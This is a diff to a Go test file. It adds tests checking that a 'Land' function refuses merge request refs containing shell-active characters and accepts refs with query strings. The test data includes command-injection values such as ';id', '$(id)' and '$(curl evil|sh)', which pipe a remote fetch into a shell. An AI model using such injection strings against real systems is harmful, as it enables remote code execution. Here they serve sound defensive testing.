@@ -161,6 +161,50 @@ func TestLandRefusesBadInputBeforeAnyCall(t *testing.T) {
 	}
 }
 
+// A merge request ref holding ; $ ( ) ! or a backtick is shell-active in the
+// ledger's landed list and event line, so land refuses it and names it via
+// ShowRef; & and = stay, so an MR URL with a query string lands.
+func TestLandRefusesAShellActiveMRRef(t *testing.T) {
+	for _, ref := range []string{
+		prURL + ";id",
+		prURL + "/$(id)",
+		prURL + "?a=$HOME",
+		prURL + "/(x)",
+		prURL + "/x!",
+		prURL + "/`id`",
+		prURL + "/x'",
+		prURL + `/x"`,
+		prURL + "/x|id",
+		"https://github.com/o/r/pull/3;$(curl evil|sh)",
+	} {
+		r := landRunner(heldWith(`{}`))
+		_, err := intent.Land(context.Background(), newEnv(r), "x-1", intent.LandOpts{Ref: ref, SHA: sha})
+		if !errors.Is(err, intent.ErrPrecondition) {
+			t.Errorf("%s: err = %v", ref, err)
+			continue
+		}
+		if !strings.Contains(err.Error(), intent.ShowRef(ref)) || strings.ContainsAny(err.Error(), "$;`") {
+			t.Errorf("%s: error does not name the ref escaped: %v", ref, err)
+		}
+		if len(r.Calls) != 0 {
+			t.Errorf("%s: calls = %v", ref, r.Calls)
+		}
+	}
+}
+
+func TestLandAcceptsAnMRRefWithAQueryString(t *testing.T) {
+	ref := prURL + "?a=1&b=2"
+	r := landRunner(heldWith(`{}`))
+	r.ref, r.sha = ref, sha
+	out, err := intent.Land(context.Background(), noteEnv(r), "x-1", intent.LandOpts{Ref: ref, SHA: sha})
+	if err != nil {
+		t.Fatal(err)
+	}
+	if out.Landed.Ref != ref {
+		t.Errorf("landed ref = %q", out.Landed.Ref)
+	}
+}
+
 func TestLandRefusesWhenRunDoesNotHoldBead(t *testing.T) {
 	r := landRunner(heldWith(`{}`))
 	out, err := intent.Land(context.Background(), newEnv(r), "x-1", intent.LandOpts{Ref: prURL, SHA: sha})
